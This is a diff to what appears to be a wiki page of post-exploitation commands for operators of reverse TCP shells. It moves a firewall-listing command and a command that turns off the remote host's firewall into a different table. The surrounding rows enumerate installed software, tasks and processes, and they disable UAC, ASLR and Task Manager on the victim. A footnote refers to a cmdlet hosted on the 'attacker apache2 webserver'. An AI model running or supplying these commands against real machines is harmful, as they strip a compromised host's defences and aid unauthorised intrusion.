@@ -29,7 +29,6 @@
 |Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
 |cmd /R schtasks\|findstr "Ready Running"|List of Remote-Host Schedule Tasks.|
 |Get-Process\|Select-Object Name,Path,Company,Product,StartTime|List of Remote-Host Processe(s) Runing.|
-|cmd /R netsh advfirewall show allprofiles|List of firewall rules|
 
 **(*)** Requires the **cmdlet** stored in attacker **apache2** webserver.<br />
 **(\*\*)** Requires files manual download from target host.<br />
@@ -42,6 +41,8 @@
 
 |cmdline|Description|
 |---|---|
+|cmd /R netsh advfirewall show allprofiles|List of firewall rules|
+|NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
 |cmd /R ipconfig /displaydns \| findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
@@ -58,7 +59,6 @@
 |Set-Itemproperty -path 'HKLM:\Software\Microsoft\Windows\CurrentVersion\policies\system' -Name 'EnableLUA' -value 0 -Force|Disable remote UAC|
 |Set-Itemproperty -path 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management' -Name 'MoveImages' -value 0 -Force|Disable ASLR|
 |cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f|Disable Task Manager|
-|NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
 <br /><br />
